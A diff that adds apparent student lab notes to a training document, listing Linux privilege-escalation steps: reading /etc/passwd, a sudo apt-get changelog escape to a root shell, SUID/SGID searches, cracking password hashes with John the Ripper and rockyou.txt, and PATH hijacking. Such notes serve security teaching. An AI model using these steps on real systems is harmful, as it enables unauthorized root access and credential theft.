@@ -201,4 +201,27 @@ Password
              23             local use 7  (local7)
 
 ```
+```
+get initial access, hostname, whoami, ip a  
+cat /etc/passwd, look for root/zeus  
+sudo -l, find the command you can execute  
+copy and paste
+sudo apt-get changelog apt
+!/bin/bash
+find / -type f -perm /4000 -ls 2>/dev/null
+find / -type f -perm /2000 -ls 2>/dev/null
+find / -type f -perm /6000 -ls 2>/dev/null
+read any nonstandard programs
+ls /etc/rsyslog.d/
+cat /etc/rsyslog.conf
+check the config files  
+/var/log, read the syslog  
+sudo apt install john
+create a passwd list, need to sudo cat /etc/passwd
+john passwords.txt --wordlist=/home/student/YourList.txt
+john passwords.txt, uses rockyou.txt
+john --show passwords.txt
+PATH=.:$PATH
+create a script that does something
+```
 ## afternoon  
